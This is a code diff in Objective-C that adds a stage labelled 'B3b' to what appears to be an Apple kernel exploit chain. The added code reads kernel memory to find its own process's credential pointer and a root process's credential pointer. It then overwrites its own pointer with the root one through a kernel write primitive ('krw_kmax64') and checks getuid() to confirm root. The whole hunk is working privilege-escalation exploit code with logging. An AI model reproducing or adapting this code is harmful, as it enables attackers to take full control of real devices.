@@ -1758,6 +1758,57 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         [self append:@"B3 SKIP no valid target or proc"];
     }
 
+    // B3b: kmax64 ucred swap (minimax hypothesis)
+    // Write target root ucred pointer into OUR proc_ro+0x30 using kmax64.
+    // kmax64 is an unsigned-max store: it succeeds iff new value > current.
+    // This tests whether the write64Max ANE path hits H18 validation on heap.
+    if (!escalated && !socketActive &&
+        [self chainLooksLikeKernelPointer:myProcRo] &&
+        [self chainLooksLikeKernelPointer:targetProcRo]) {
+        uint64_t targetCredPtr = 0;
+        krw_kreadbuf(targetProcRo + 0x30, &targetCredPtr, sizeof(targetCredPtr));
+        uint64_t myCredPtr = 0;
+        krw_kreadbuf(myProcRo + 0x30, &myCredPtr, sizeof(myCredPtr));
+        BOOL maxViable = targetCredPtr > myCredPtr;
+        [self append:[NSString stringWithFormat:
+            @"B3b KMAX64_PLAN myProcRo=%#llx +0x30 myCred=%#llx "
+            @"targetCred=%#llx maxViable=%d (target>ours=%d)",
+            myProcRo, myCredPtr, targetCredPtr,
+            maxViable ? 1 : 0, maxViable ? 1 : 0]];
+        BOOL b3bHeap = (myProcRo + 0x30) >> 32 != (scratch >> 32);
+        [self append:[NSString stringWithFormat:
+            @"B3b target_addr=%#llx isHeap=%d",
+            myProcRo + 0x30, b3bHeap ? 1 : 0]];
+        if (maxViable && [self chainLooksLikeKernelPointer:targetCredPtr]) {
+            [self append:[NSString stringWithFormat:
+                @"B3b KMAX64 ATTEMPT addr=%#llx val=%#llx route=write64Max",
+                myProcRo + 0x30, targetCredPtr]];
+            int b3bStatus = krw_kmax64(myProcRo + 0x30, targetCredPtr);
+            [self append:[NSString stringWithFormat:
+                @"B3b KMAX64 status=%d error=%@", b3bStatus,
+                b3bStatus == KRWStatusOK ? @"none" : krw_last_error()]];
+            if (b3bStatus == KRWStatusOK) {
+                usleep(200 * 1000);
+                uint32_t newUID = (uint32_t)getuid();
+                uint32_t newEUID = (uint32_t)geteuid();
+                escalated = (newUID == 0);
+                [self append:[NSString stringWithFormat:
+                    @"B3b RESULT uid=%u euid=%u ROOT=%d",
+                    newUID, newEUID, escalated ? 1 : 0]];
+            }
+        } else if (!maxViable) {
+            [self append:@"B3b SKIP targetCred <= ourCred (kmax64 can only increase)"];
+        } else {
+            [self append:@"B3b SKIP targetCred not a valid kernel pointer"];
+        }
+    } else if (escalated) {
+        [self append:@"B3b SKIP already escalated via B3"];
+    } else {
+        [self append:[NSString stringWithFormat:
+            @"B3b SKIP socketActive=%d myProcRo=%#llx targetProcRo=%#llx",
+            socketActive ? 1 : 0, myProcRo, targetProcRo]];
+    }
+
     [self append:[NSString stringWithFormat:
         @"=== PHASE B COMPLETE === escalated=%d", escalated ? 1 : 0]];
 
